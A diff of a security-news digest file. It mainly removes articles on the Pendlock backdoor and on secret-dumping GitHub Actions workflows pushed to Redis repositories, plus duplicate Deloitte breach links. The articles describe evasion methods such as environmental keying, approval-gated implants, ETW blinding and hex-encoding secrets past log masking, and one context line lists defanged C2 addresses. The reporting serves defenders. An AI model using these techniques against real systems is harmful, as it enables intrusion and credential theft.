-The project continues to move away from long-lived API tokens and urges vendors to support OIDC workload federation or public-key authentication, or at least to offer revocation endpoints that work for whoever holds a stolen token.
 
 ### [Preparing corporate infrastructure for holiday security incidents](https://www.kaspersky.com/blog/business-festive-season-cyber-resilience-2027/58905/)
 2026-12-16 · Kaspersky Blog · Secureworks
@@ -11929,64 +13505,6 @@ If you want to try this in your own environment, start with the example config o
 
 If you don't have a cluster to send the logs to, you can start a free trial of Elastic Cloud.
 
-### [New Pendlock Rust Backdoor Runs Only on Attacker-Approved Computers to Evade Detection](https://thehackernews.com/2026/12/new-pendlock-rust-backdoor-runs-only-on.html)
-2026-12-16 · The Hacker News
-Evidence: press · 2 sources · full text
-
-> The malware was first detected in October 2026
-
-Cybersecurity researchers have disclosed details of a new Rust backdoor called Pendlock that executes only on machines the operator has approved.
-
-The backdoor, according to Bitdefender, has been detected in two intrusions at a U.K. and an Italian organization. The malware was first detected in October 2026.
-
-"The stager fingerprints the host and waits as the server holds it in 'pending,' and only on approval does it receive the main implant," Bitdefender said. "That implant arrives re-encrypted with a fresh key and locked to the computer name the stager reported, so a copy taken anywhere else exits immediately."
-
-The approval gate mechanism is significant as it evades sandboxes and ensures each download is unique, thereby defeating hash-based detection. If the server response is "denied," no payload is released, and the stager exits.
-
-The attack leverages a known technique called environmental keying, which uses cryptography to constrain execution to a specific target environment based on values present only on that machine, such as computer name, network shares, and volume serial number.
-
-"By generating the decryption keys from target-specific environmental values, environmental keying can make sandbox detection, anti-virus detection, crowdsourcing of information, and reverse engineering difficult," MITRE notes in its ATT&CK framework.
-
-"These difficulties can slow down the incident response process and help adversaries hide their tactics, techniques, and procedures (TTPs)."
-
-Pendlock is no different in that the malware is locked to the victim, with the threat actor building the implant for one particular computer. If it's copied to any other machine, it terminates immediately and does not trigger the malicious behavior.
-
-Bitdefender's analysis has found that attempts to run Pendlock at the U.K. organization were blocked by endpoint security solutions. However, that was not the case with an earlier victim in Italy, where the malware did execute, ultimately leading to the discovery of an older C++ version and a Go-based Linux RAT called Orion that share the same infrastructure backend.
-
-Pendlock is also a Rust rewrite of OpsAgent, a C++ remote access trojan linked to an extortion threat group called AuditTeam, according to Kaspersky. Attacks mounted by the crew have targeted dozens of organizations in Russia, Italy, the Philippines, Hong Kong, Senegal, Finland, and China. The campaign is assessed to have begun in January 2026.
-
-Ransom notes dropped by AuditTeam demand an 'Audit & Consulting fee' in exchange for vulnerability reports, framing extortion as a paid security audit that Kaspersky has called a distinctive model among ransomware groups.
-
-OpsAgent offers file system management, process injection, privilege escalation, keylogging, screenshot capture, shellcode injection, and network pivoting capabilities. Over the course of the campaign, the framework has witnessed a transition from C++ to Rust (called OpsAgent-rs), while adding new capabilities including interactive shells, directory creation, and WebSocket upgrades.
-
-"Its command-and-control domains use Amazon CloudFront subdomains, which OpsAgent discovers via a public GitHub repository," security researcher Vladimir Nestor said. "Two specialized modules extend its functionality. These tools let the group neutralize defenses and optionally destroy data."
-
-This includes an antivirus/endpoint detection and response (AV/EDR) killer module that uses a signed Jiangmin driver to disable security programs, and a cryptor module that terminates database processes, encrypts files, and removes shadow copies.
-
-Pendlock extends OpsAgent with a multi-stage deployment process and an approval gate that ties the main implant to a single victim. The stager is launched by a loader that only opens in the victim's domain. The loader is used to sideload a DLL, which is used to decrypt the Pendlock stager and run it inside a hidden, suspended "msiexec.exe" process.
-
-Specifically, the loader derives its key material from the system's Active Directory (AD) DNS domain name, binding its functionality to the organization. The second lock is what restricts the implant to the one computer.
-
-Next, the command-and-control (C2) server builds the implant for the host that sent the request and embeds a hash of that machine's computer name inside its encrypted configuration. The implant then constructs the hash of the computer name at its end and compares the result with the sealed value. It proceeds only if the values match.
-
-"In the U.K., the commands that launched the chain came from another internal system running AhsayCBS (Ahsay Cloud Backup Suite), a backup product," Bitdefender explained.
-
-"The U.K. implant (version 2.5.3) uses the computer name that the requesting stager reported, so a copy delivered to the victim's system is bound to that system's own name. Environmental keying is the one feature that version 2.5.3 adds over 2.5.2. The Italian implants we analyzed (version 2.5.2) had no keying, and one version 2.5.3 build served from the Italian C2 had it turned off."
-
-Given that the Singapore-based company patched two vulnerabilities in its backup solution (CVE-2026-105133 and CVE-2026-105134) around the same time, it's suspected that the attackers may have exploited them as an entry point. However, Bitdefender is careful to emphasize that it found no evidence that "the vendor or its product was otherwise involved in this activity."
-
-It's worth mentioning that the two vulnerabilities have been weaponized in the wild as an exploit chain to bypass authentication and achieve command execution, allowing attackers to drop web shells, stage payloads, and conduct reconnaissance.
-
-Pendlock supports 40 commands that allow interactive shells, file management, screenshot capture, keylogging, clipboard theft, process enumeration, code injection, credential theft, and execution of .NET programs and Windows executables entirely in memory. It also supports peer-to-peer links so that a machine lacking internet access can be controlled through another host connected to it.
-
-Simultaneously, the malware takes steps to blind Event Tracing for Windows (ETW), makes Windows kernel calls through instructions inside ntdll, and installs no persistence mechanism of its own. The stager, for its part, loads the implant reflectively, effectively leaving no traces of the backdoor on the disk.
-
-It's unclear who is behind the newly discovered attacks, and if they are financially motivated. Bitdefender also noted that it found no ransomware or ransom note on either of its victims.
-
-"What first looked like a single blocked side-loading attempt on one UK system turned out to be the visible edge of a larger operation," Bitdefender said. "The operator came prepared with a loader keyed to the victim's own domain and a service-driven launch from another internal host."
-
-"Behind that sat a C2 that releases payloads only to hosts it approves, re-keys every download and locks the implant to one machine. When the loader was blocked, the operator rebuilt it and tried again, three builds in nine days"
-
 ### [Attacker Rigged Bex Log Redactor to Leak Cloud Secrets](https://www.infosecurity-magazine.com/news/bex-log-redactor-cloud-secrets-leak/)
 2026-12-16 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -12226,7 +13744,7 @@ This presentation was featured live at LABScon 2026, an immersive 3-day conferen
 Keep up with all the latest on LABScon here.
 
 ### [You can't leak an OIDC token your Worker never sees: OIDC bindings for Workers](https://blog.cloudflare.com/oidc-workers-bindings/)
-2026-12-16 · Cloudflare Blog · Cloudflare
+2026-12-16 · Cloudflare Security · Cloudflare
 Evidence: first-party · single source · full text
 
 > If either token leaks, an attacker may be able to use it before it expires
@@ -12838,62 +14356,6 @@ Review what your AI agents can reach. Scope agent roles and put guardrails in fr
 Bring identity provider, cloud, and Kubernetes logs together. An analyst can then follow one identity from sign-in to cloud action in a single threat.
 
 New to Wiz? request a demo to see how Wiz finds the identity attack paths in your environments.
-
-### [Two Redis Engineers' GitHub Accounts Hijacked in Attack Targeting Linux Package-Signing Key](https://thehackernews.com/2026/12/two-redis-engineers-github-accounts.html)
-2026-12-16 · The Hacker News
-Evidence: press · single source · full text
-
-> The firm assesses that the workflows probably ran and the attacker probably obtained the secrets, on four points, though it found no record of secrets leaving GitHub and no dump...
-
-An attacker used two Redis engineers' GitHub accounts on Monday to push secret-dumping workflows to nine of Redis's code repositories, according to two security firms.
-
-Two of those workflows reached for the part of Redis's build system that holds the key used to sign its Linux software packages.
-
-Whether the attacker obtained any secret is unresolved. No tampered software release has turned up, and nothing Redis publishes to its package servers, container images, or code libraries has changed since before the attack, as of today. Redis has not commented publicly.
-
-How the attacker gained access to the two accounts is not public.
-
-Why a Benchmarking Tool Put the Signing Key in Reach
-
-GitHub Actions runs a project's build jobs and hands each job the stored secrets it is allowed to see, and anyone who can write to a repository can add a new job.
-
-StepSecurity, a security company that reconstructed the incident from GitHub's public records, traced the most serious exposure to memtier_benchmark, a load-testing tool Redis maintains and ships through the same package servers as the Redis server itself.
-
-That tool's December 8 release ran a signing job in an environment named Build that loaded the private key for the packages.redis.io APT indexes. The environment limited neither which code branches could use it nor who had to approve it, so a job on a throwaway branch could call it, and both of the attacker's workflows in that repository requested it.
-
-The key is the one Redis's install instructions tell Debian and Ubuntu users to trust, and it signs the index that tells the system a package is genuine.
-
-Copying it alone would not let an attacker serve a fake package. That would also require write access to the storage behind the repository, and if the key left the build system, Redis would have to issue a new one for every user to import, as the researchers set out in their technical analysis.
-
-Across the nine repositories, the attacker pushed 27 commits in about 15 minutes: one harmless probe, then 26 secret-dumping workflows. Each read every secret its job could see and either printed it to the public build log, hex-encoded so GitHub's masking did not catch it, or wrote it back into the repository. None of the payloads sent data to an outside server.
-
-Aikido Security, the application security firm behind the initial disclosure, says the secrets the workflows could read include Amazon Web Services keys, two GitHub App private keys, a publishing token for the jsonpath_rs software library, and tokens for OpenAI and Claude Code.
-
-A second account cycled the same branch three times in the Redis Cloud Terraform provider without pushing a workflow, and a tag push from it started that provider's version 2.21.0 release during the window. The firm reviewed that release and found its changes routine. Who pushed the tag is not known.
-
-What actually ran is harder to pin down. The attacker's workflow survives in a single repository, with a single run that records no jobs, and the run numbers show four earlier runs that were deleted.
-
-The firm assesses that the workflows probably ran and the attacker probably obtained the secrets, on four points, though it found no record of secrets leaving GitHub and no dump landing on any branch.
-
-What Redis Users Should Do Now
-
-Both firms say to pause automatic upgrades rather than assume a breach, and to pin what is already installed.
-
-Pin Redis packages, container images, and the Terraform provider to versions released before December 14, and inventory anything installed since.
-
-Because a version number alone will not catch a file swapped under the same name, pin package checksums or install from your own mirror, and pin images by digest.
-
-If you run the official Redis 8.2, 8.4, 8.6 or 8.8 images, note that they build the Search, JSON and time-series modules from GitHub tags that are not write-protected, so a moved tag would reach them on the next rebuild. The redis:8 and 8.10 images use a checksum-pinned archive instead.
-
-Watch the signing key's fingerprint for any change, and verify any replacement through a different channel than the one it replaces.
-
-Until the company says it has rotated the affected secrets, Aikido says, treat them as in the attacker's hands.
-
-This is the third such incident at a major vendor this month. The next day, an attacker ran a near-identical workflow template in the bex attack, though a shared template does not prove a shared operator.
-
-On December 5, the HashiCorp attack used two automation accounts to push secret-stealing code to 12 repositories, after which the vendor paused its releases and told users to hold automated upgrades.
-
-What the attacker reached and whether the signing key was exposed and has been rotated are questions only Redis's own audit logs can answer. The company has not yet said.
 
 ### [Hacking the Law](https://www.schneier.com/blog/archives/2026/12/hacking-the-law.html)
 2026-12-16 · Schneier on Security
@@ -15281,10 +16743,6 @@ scripts/fetch-app-kubeconfig.sh (generation one, reverted)
 
 scripts/restore-keyvalue.sh (generation one, reverted)
 
-### [Accenture finds 90% of organizations lack cybersecurity maturity to secure AI deployments as attacks outpace defenses](https://news.google.com/rss/articles/CBMi5wFBVV95cUxPOWtiZE1sVV9NWEVnYzBVVnY5SnBHLU55N3BKOUpVVGl4S01ra1F3VjBLYUFRM0tSVjZGVk1YMkRVLV80OE9BOUV5TmtkUldsRnlXM3NxdHQ2blZ2SVJJUlJ4VUdnSkprZ29RREZXOEhfektDT1BMS08zVXIwLVZIQXFPcXZPa3kyYndrRkVEOXFzSHY4NW85RzlfQVVGdzMzUVZXS0VuRnYteHBSOE5UaHMtanlVTVVRRklRNDR2NmdmOHVxQXRvQ3dQRTFta2lJeHBpanJZOFJkSXA1aWJfeGtiMndIdkU?oc=5)
-2026-12-15 · Google News: Accenture · Accenture
-Evidence: aggregator · aggregator only · no text
-
 ### [Spying to Steal: The Nvidia Affair](https://thecyberwire.com/podcasts/spycast/763/notes)
 2026-12-15 · The CyberWire
 Evidence: press · single source · full text
@@ -15953,10 +17411,6 @@ Network indicators
 
 C2 82.23.246[.]75 137.220.155[.]23 134.122.130[.]202 134.122.128[.]145 URL hxxps://gitee[.]com/standar/plug-in-2/raw/master/QQGame[.]exe
 
-### [Ransomware attacks up sharply in February](https://news.google.com/rss/articles/CBMihwFBVV95cUxQT0p5QzNqcTl5Snl5S3NBbnMwejJITFdBOXJTc21SSlZRUzZTajhsQXJrMWItRTNfRi1ZTndGR2pjWFdpLW03Z1VaQUJ4QWwwVThlTFFFRXFmOElNeXV4U0F2aXl4MUk4THRKVXFzd2gwUUkxYUdqSWtOWUd3cXZmNzd5TzBuX2s?oc=5)
-2026-12-15 · Google News: NCC Group · NCC Group
-Evidence: aggregator · aggregator only · no text
-
 ### [Fake AI Launches, Real Threats: Inside an NVIDIA and OpenAI Phishing Campaign](https://cofense.com/blog/fake-ai-launches,-real-threats-inside-an-nvidia-and-openai-phishing-campaign)
 2026-12-15 · Cofense Blog
 Evidence: first-party · single source · full text
@@ -16210,10 +17664,6 @@ Figure 5: Timing of exploit attempts, initial access, and full control during th
 Agentic offensive frameworks like ARTEX AI can select and execute attack steps with limited human oversight, and their infrastructure and tactics change from one run to the next. Their infrastructure shifts quickly, and no two runs look the same, which makes them hard to track. Join Recorded Future's Insikt Group for a look at how these tools work, what a controlled test revealed, and what it means for defenders.
 
 Register for the Insikt Group Briefing →
-
-### [Deloitte data breach exposes US employee payroll records](https://news.google.com/rss/articles/CBMiiwFBVV95cUxPOXlSUlRqU2tyczBYeVBVazFhODc4ODN1Y1RvSVhNYjZpMWVJX1NHeXN1YWVpUTdsMnYwWkJsTXpFVjVaZWowc0JKd2VkWWpGVE1Gb3hnSDg5MFBEVnJrby1UMUZGel91cWYwSXFpSDdBdzc0QmVhNFhfaDNRb2FWNmNPcWNoY25vb2dJ?oc=5)
-2026-12-14 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
 
 ### [Booba Project: A New Extortion Group Targeting Healthcare](https://unit42.paloaltonetworks.com/booba-project-extortion/)
 2026-12-14 · Palo Alto Unit 42 · Palo Alto Networks
@@ -18741,10 +20191,6 @@ Disclaimer: The data and content written in this blog is based on on open web in
 
 The post Building Your Cryptographic Bill of Materials: The First Step Toward PQC Readiness appeared first on Cyble.
 
-### [Deloitte discloses data breach affecting employee payroll info](https://news.google.com/rss/articles/CBMirwFBVV95cUxOYkNaeklmbXRyemVCSTJ0VHJIZ0NGLWZmcUs5LUxBeWJCRThNREUwVGl5bXpvTkF2S1JJdEtuRGxPemNDcER5R2dQWGdQdlVJRTR3UXJBb09VUjVWWF9EbXVZMjBQcHB3Z2t2OWVrRnhoRTNRWVVnY2lkN3dWcEZaSVBFbHpkeFdLOWFpOUtQcmpidkdwSEFLR2VEb2NJVTBaZTIxcHdoSkl1QXVGcUFr0gG0AUFVX3lxTE1SSV9sVzhUdWpHUkVJQmgxSm1DVFYyWUlOcklYcWxMX1hzbEFENGxuQWlWOV9wT01xUk5rOUdIdWwzS2FmYi1Ob0lIRUNUOHVIMFd3MENhU3I2Z3k0V0d6NFFnMXN1X1RFMHp0MWFGdkhCRWVRdTlfdlUtYk1ZdVhvcWotYW5IcVNZNHNxamNob2hLTHdOLWJfb1BYZHpQWDVoaURmYUI2WTk0azF3b1Z0MTdZTw?oc=5)
-2026-12-14 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
 ### [UK Holds Largest Ever Cyber-Attack Exercise](https://www.infosecurity-magazine.com/news/uk-holds-largest-ever-cyberattack/)
 2026-12-14 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -19237,52 +20683,6 @@ Search logs for the request and file indicators listed in “Appendix A”
 2026-12-14 · Google News: Trellix · Trellix
 Evidence: aggregator · aggregator only · no text
 
-### [A week in security (December 7 – December 13)](https://www.malwarebytes.com/blog/news/2026/12/a-week-in-security-december-7-december-13-2)
-2026-12-14 · Malwarebytes Labs
-Evidence: first-party · single source · full text
-
-> DoorDash customer and driver details stolen in AI-assisted attack Your bank may have sent your SSN to Reddit and X Hackers claim they leaked Liberty Mutual customers’ home...
-
-Last week on Malwarebytes Labs:
-
-Nestlé confirms hackers accessed employee, consumer, and partner data
-
-Hackers reportedly breached two Pentagon networks
-
-Cyberattacks hit unemployment systems in at least 17 US states
-
-Malicious Chrome extension secretly redirects your bank transfer
-
-Anthropic reins in Claude as Microsoft urges Congress to head off AI doomsday
-
-Lattice loader uses Deno to deliver RATs to Windows PCs
-
-Malwarebytes earns PCMag Editors’ Choice, five Readers’ Choice wins, and a perfect AV-TEST score
-
-New Mac malware hides your browser from you while hackers use it
-
-Update Chrome to fix six critical vulnerabilities
-
-Check this setting to stop your Hisense TV from sharing viewing data
-
-Windows flaw could let attackers bypass sign-in. Update now
-
-Update TeamViewer now to fix a 10-out-of-10 security flaw
-
-UK’s under-16 social media ban: Which sites will it cover and will kids be safer?
-
-DoorDash customer and driver details stolen in AI-assisted attack
-
-Your bank may have sent your SSN to Reddit and X
-
-Hackers claim they leaked Liberty Mutual customers’ home photos
-
-Stay safe!
-
-Your name, address, and phone number may already be for sale.
-
-Data brokers collect and sell your personal details to anyone willing to pay. Malwarebytes Personal Data Remover finds them and gets your information removed, then keeps watch so it stays that way.
-
 ### [Australian supermarket Woolworths using ‘manual procedures’ to get food into stores after cyberattacks](https://www.theregister.com/security/2026/12/14/australian-supermarket-woolworths-using-manual-procedures-to-get-food-into-stores-after-cyberattacks/5316291)
 2026-12-14 · The Register Security
 Evidence: press · single source · full text
@@ -19345,10 +20745,6 @@ Okta and Auth0 production platforms and services do not rely on the affected HCP
 
 ### [What is ARTEX? A cybersecurity expert explains hackers’ new AI-powered tool](https://news.google.com/rss/articles/CBMirAFBVV95cUxOcXpTWFZYdV9WWC1uZWp0LWlaVkpYcUNDazZ5Z0E1cno5M1lOeS11MnJ1YU9INlJVdFZHVFZZbnZSdVJWOU5laFVkWkJWdHROY2Zua3RQaUhxaHppYXROYnhsLXZON3VrSG5tWHJXMmppQS1sNWZHQWpCczNCS0JDSHFzeVNpRUVyMjlNdHVteUo3SW4tRnItZEJWZ2htaEktOVRuNldpYzBJTDRF?oc=5)
 2026-12-13 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
-### [Cyberattack at Deloitte, one of the world's largest consulting firms](https://news.google.com/rss/articles/CBMif0FVX3lxTE53dnpLaFlGNUZyMWg1T1BReUpoSmtuOG81ZnR2YWJ3MGthdnlXbkR1MEVGeE5oWTd2Vkx5ZVcwOUpxb1VRMktDZEZ1Y3lVTTNiUUJZR3ROLVdiWnI2SjNkLU0wVk5zNXhZVDA1OUREdWxxM3hHQ1RrV1ZjdktMMmc?oc=5)
-2026-12-13 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
 ### [NemesIIS leads to multiple strains of ransomware](https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware)
@@ -19722,34 +21118,6 @@ CryptoGuard intervened against the .sorry encryption on both Incident 2 servers.
 ### [Alberta’s breach shows who controls the story now](https://news.google.com/rss/articles/CBMikgFBVV95cUxQajZ1Y1owSUxESEgwSVJ3cFltallPZmJtdDRWWkM1OGI0UnNLVDZYRENXcDVxazlqV2Rndm91aTN1S3RXb2tIcEhYdFpuMnF1UTE0c3REc0c1bDdVU2hsV3dkVklRUlQ5dHhrQWdNbWJ5QkRoTmZ4bjRlVjF1RFFoS2hGMUJDeTNqSDJaSWw3QldIdw?oc=5)
 2026-12-12 · Google News: NCC Group · NCC Group
 Evidence: aggregator · aggregator only · no text
-
-### [Deloitte sells cybersecurity advice, yet hackers got into its own payroll records. 5 questions every worke](https://news.google.com/rss/articles/CBMinwJBVV95cUxQLXpRMkFMY3hOYk1BbUc3a3JoNk4xQmpoQk5lb283ZTNEb2cxWDRFb01yRnNqa29teGg1MVVMZktDTWRuT2dLS2FzSng1Y05xcmtGVllEb2g3NTdTNHdwYk9jLVBVWms2aTZLaTc5c1pfX2hGR1IzWS1TUHlfVGlxbFVNc1g2d1p2MVFkNE12Rnp2UFpJZXNRX1ZIallMbEVNbUUza0tIMHRuMUZmU1BBRmIydk1iaThXejRENnVVbTFnVkNFbTRHMWxlWm5VVU40ODBWRFZ4dzRNMm4xU09NTUJaUjhqeVpSdXE2RW5ia2dzOHQzbEFYaGxPYTZLckFMMV80RlNLcDNtRU9kOXlaMnhuLWtXLVNZT1hOS3JHSdIBpAJBVV95cUxPcVcxcFRWczd6ajhEQlZrd3RTVjhDVVBmaU9DMkx6MHN6SGNEVFpIUlJUMVVuRmdLbzB3STlIM2h3RXpCbnhSZi1rU2lJMVcweW1ldWp3M3hSWmdmWllGbl9RWTF5UjVuMkdYbExoRzY2bVB1QmNuS3plY1lrQzhTZHI0ZnVrZ29NT0dBMHpiZnlRVUlfcTlSNGZ2YThBMHN3MlRGVlBtOFZOMmU1eUIwc19lSWRDNjQ3VzBPWHhBaWRWUVF0SHgtX2RUWFNQWjlNYXJUYURZMndIS1lOdHo2bEZrRUFuNWhraXVHR3VwUklWd1VmcGhBamZjU0lEVU5KdVBwN3E0MzBTcnZyZmptM040enBfRU9vUXhZQWljeWxPeDQ5?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
-
-### [Deloitte Says US Employee Payroll Data Affected By Cybersecurity Incident](https://news.google.com/rss/articles/CBMitAFBVV95cUxQLWRSNGd5V3hJMGJsNHBoVmthallYWnhsS1J4NHVjZThvZzVmREtIb0h2cFZaRTA2VnpfbFlWaFE3bVZnbzhPRTlGSURrZVlDWjZKakpfTkhNbS1oSm9ZdmJBZnpDdEFnTUpZRTNRd2VpVUFnLTByMUtDTXN0Q0VSdXljalNETllGemQwVWVSQk5TSzdUYmZNazRDZlRnNjl4T0ROVW43VjlKc3lEZUxZdnlzUlLSAbwBQVVfeXFMTmVmZXQxSUZXTmJzYkI4amgwell6Nnota3FSd0pwTnQycU8zeVBsMUN4Z3prMU9xaUYtZzRpbVoyQjJTbDBULXN6Y0xYTGxvUGhwUVZhLWhkVVpYcWVYZUxzZVJLSzhKcmc0eUx5OU5FUGU5Q0VweTVNV1U1U25DRS1BS0cwQXVmRFYzMkhYbHV4dWdhNXluWFlFTzBJQlBmbHczN0hwNzlfYmFyNmdoZkxQZ2g2MllEQ0IxbFc?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
-### [Deloitte US Payroll Data Hit By Cybersecurity Incident](https://news.google.com/rss/articles/CBMimAFBVV95cUxQcG85Ty10SnpZNHM1OEhEc0tNZXQ1QXNrV292c0Q4bmtvOUVPVmVYcGFxZkZtd0VfQjBGUE5wdnVwa0tGcWU4dUlzTUkyc0c5V0lSaE1GNWo0eGRDdkNLMHgwTzJoNVRUQ3NlV3RsTG81MUUxZGxac2FaWVhSYUg5ZDlBeW9UMWtsaksxSmFYY3duOTRocXZmVw?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
-### [Deloitte US tells staff about payroll breach 80 days after intrusion](https://news.google.com/rss/articles/CBMirwFBVV95cUxQTGhiSTRuaXBROEEySzNqdXBiX3F5VW9xUEpkeTlhOHZoWWpQTUlKQTZlckFEa2phQ1pvekt0SlZKQlpqckRQbmdoME1wOHpRNnlFSldxU1hvTTMxM3AzQ2ZFcnZWZGxLQXlEQ3B4MVhFYXlGeVdmSGMtSEZBNlBRakR3MVhuNW9KOFVXUDlvSl9za2hDT2k0Q3ZEa19GSUZIRXpJQ1YwOVc4ZFZkX2Q0?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
-
-### [Deloitte Confirms Data Breach Exposing US Employees](https://news.google.com/rss/articles/CBMikgFBVV95cUxNLU5TTDY3dXA2ZXJZUFdOMFdXSzJZenl2cVBLaHViM1VtMmpnZURoWlhrWWRHb3FmVkc3VF9KaS05N0FWamhkaFRuNG9sNDh3OW8xMlFsWFZzNWxhY1BaZm04UXoyVXRIZE1BczJ4THJsd1BJWkpWbDc2OTNGQ0J5OW1Ec0NaR1ZfY0d4MVhqT0Mwdw?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
-### [Deloitte Discloses Cyberattack on US Employee Payroll Records](https://news.google.com/rss/articles/CBMiekFVX3lxTE13cThvMFJubUl2dlN4MDg4bnV2NkZTczFYNElQajNpZVpwbGNQUFpIZFN3YmZTVHl6RU9MZEs2NWFUNEpkM2hlblNibFR5V2xFR3F5UHJXWFFTM05zcnliQkxoNHBXdzFQRy1BR2thQWo0aE1FQTVqS3F3?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
-
-### [Deloitte reports cybersecurity breach impacting US employee payroll information](https://news.google.com/rss/articles/CBMiqgFBVV95cUxPM0owTXJVTHZTYjB4ejdqSmxaRmNxa2pMUmxISjNOVkcxMkg5MFBxU2t6RWNaaTJaXzc5MGxsdGlDRGI3UWtXeGtSRXAzaUUwYnFLMERIWUtTTVNvMU1RUGkxMVFBOTR3UGk1azVsWUs0VnhqeVdhUkVMVjhGMnl0MHBjbk43WlJRR0pBSzdmRE9kZXMtWl92aUl3OHNvY2dQdk9DS1hUd2Q3Zw?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
 
 ### [Zotero MCP Server Compromise Delivers Malfunctioning Windows and macOS Malware](https://socket.dev/blog/zotero-mcp-compromise?utm_medium=feed)
 2026-12-11 · Socket
@@ -21571,29 +22939,9 @@ This experiment showed one thing: investigation is becoming more important than 
 
 As the work went on, we realized that how well the SOC and Data Science teams work together has a direct impact on the results of the experiment. Sharing feedback and looking for ways to optimize together are mutually beneficial ways to collaborate. When we build shared processes across teams and understand how each team works, we get better results and find original solutions. This helps us improve the quality of our products.
 
-### [Texas unemployment portal still down; experts discuss potential AI-assisted attacks](https://news.google.com/rss/articles/CBMivgFBVV95cUxPdG55dE1hZVdWZ01CcnlGNzBzNEJHTnZCRkJxWGxUbjY5QzZLN01WbnVvbzF0dFZlUnYzXzdzcU9tMjhnTGJnbVp0NmtBdTMxcGU4ZkFZM3dTZTVRRFRPUWhMSC1EVnpSVlJEYUtTcGJTdWpiUnBSYU91bXpCUUxadXhKbzZuQllKdXVRNEFtaVVqckhvbXY5Rnk1RlFITmZYeFNZYm9veHZEZjI0ZHFuTWdScUdPMEpaVnMydFJn?oc=5)
+### [Texas unemployment portal still down; experts discuss potential AI-assisted attacks](https://news.google.com/rss/articles/CBMiwwFBVV95cUxPMzZGSnpxeURIU2VHcVNZcHI3Nm5ISDdCM1lLTnAzNUc2V3FHYzZSTTRCWmtHQ3NfdkZoUlZKQ29NTldNczNQMXFlNko2eW4tY191SlU2WEswRGdHMzBBbDNEOTdTVGxpMUhTUHNBTlY0cjZqeUo3aHZWQ3hFV3lnWDlLRnR6UTF3eFZsZ0pnaXhXallIY04xbEc4TFlHNHZwcE5Kc2c0cW5TSWE2TndjU1lRbkxUUVRwOVpUMURTQjRsWnc?oc=5)
 2026-12-11 · Google News: NCC Group · NCC Group
 Evidence: aggregator · aggregator only · no text
-
-### [Deloitte says US employee payroll data affected by cybersecurity incident](https://news.google.com/rss/articles/CBMivAFBVV95cUxQSE82YlFQcXliNVZXMHZlSTZDZG4zdERfcWtjZ2JSbnE5WU9wU2taaENYTjdlVG9ES2tTdV95QnJxbGhnVnhXVHAtNjRBcmRvdVNFLWE0UFJpeVUxcElhQmhfT0JOUnAwTFRCZFFxLUw1eGhwZDJ6emQzVnlJOUFzSkNzb0xBLXRKNXRTTFB4UmNqMWtxaFFCcHoyMTBBbDBPY1VMWVB0RUtHVHhBRXo2UGRMZ0NDdGY2NnRaMw?oc=5)
-2026-12-11 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
-### [Deloitte says US employee payroll data affected by cybersecurity incident](https://news.google.com/rss/articles/CBMi2wFBVV95cUxNbDVnWE9oU2hMeDZfa21wSjE1bE9TWnFSeFZWOFY3d2pfZURKeXBiY2U0NWxLcXhJbFJHVWltMGJzM21BVXVnaHlPdlJhQkxVblA2Xzl2dzE0OW1VNVprOWhDckpjcWtxUWstblFRekNFRGlfeGNjSFA5UFcxR2lqREJsZHA2M1JXT1JFX1FMekVtMk9TYXlTQ0g4c0ZCU0NNMEtGZnQyczFkaEpQS3pkTjVvem1MbWtwQmFybkcwaU5pMjhaNkhwNGpWSVRlc1Nmc3U3Y2JaVEFZY0k?oc=5)
-2026-12-11 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
-### [Deloitte says US employee payroll data affected by cybersecurity incident By Reuters](https://news.google.com/rss/articles/CBMiygFBVV95cUxNUXlzQ2d1RmRodENKVEx1ZXJ5UV9ma3YybDhCTlVGVG9WYkh2RTBuRWk2MnREbTNvelVEYTg4WExQQTRsNVh4d1BFYW91UDFyci10UW12S3NKZ3FMaURwbmI1SEFydm5mSEpsRlJMcXdtUFJqY09HYlhOMUdZN0VCQ1JNem5nVDRmbElyQzN6Vjk3TVFEMlpTa21WNTRrS0NDU1J6Y0pYYWlZeTNyZC01MlhabF83NXZMbk96NDZGbkNldm5CYW1ib0N3?oc=5)
-2026-12-11 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
-### [Deloitte US Payroll Data Hacked in September Cyber Incident](https://news.google.com/rss/articles/CBMirwFBVV95cUxPY0Z6V3hpY0o0aHNQRDFueWZZNm5WelQ3U0szZ1NUdVRlcUE5VEFQcy1NNzNzZGF0ZFQ0QURaaFU2YmNPcDExYWdTMUExSmIyM3JqWjhUeHZyNXBtNHJhbUpfazl3UXd6R0lOdmo2TnJycEtMOWkwWUg3VktMN0xtU3FSVVpULUotSEJPQnVhSExGWWRBaHB1RFVoclhQUFJCczVGbm5GY1J3UEhmYUNz?oc=5)
-2026-12-11 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
-
-### [Deloitte says US employee payroll data affected by cybersecurity incident](https://news.google.com/rss/articles/CBMixAFBVV95cUxPYUxxZmlPcUJvQzNqVHQ2cnZ3TTI4Wktqd1B3Skt3S09pY09fTURzUllERXEzQldYRUdMX0QtVG85d3pWQW5uYVVNNU55OGNFOTVvakRQWjIwd1pEQmNMcUdCbzgwR3hGdHZLX0pZVU9KeFh6TjRZTUlQaUlmQ3A0VTR6bjRCY2pTS3F5ZFhUZzdyVFYwVnpoU0MtTEpEOEhXOWhzblFpMmlKWTdFTzJ3NEh1bUJZVjFiXzBLZ2g4V1ZBQ2dQ?oc=5)
-2026-12-11 · Google News: Deloitte · Deloitte
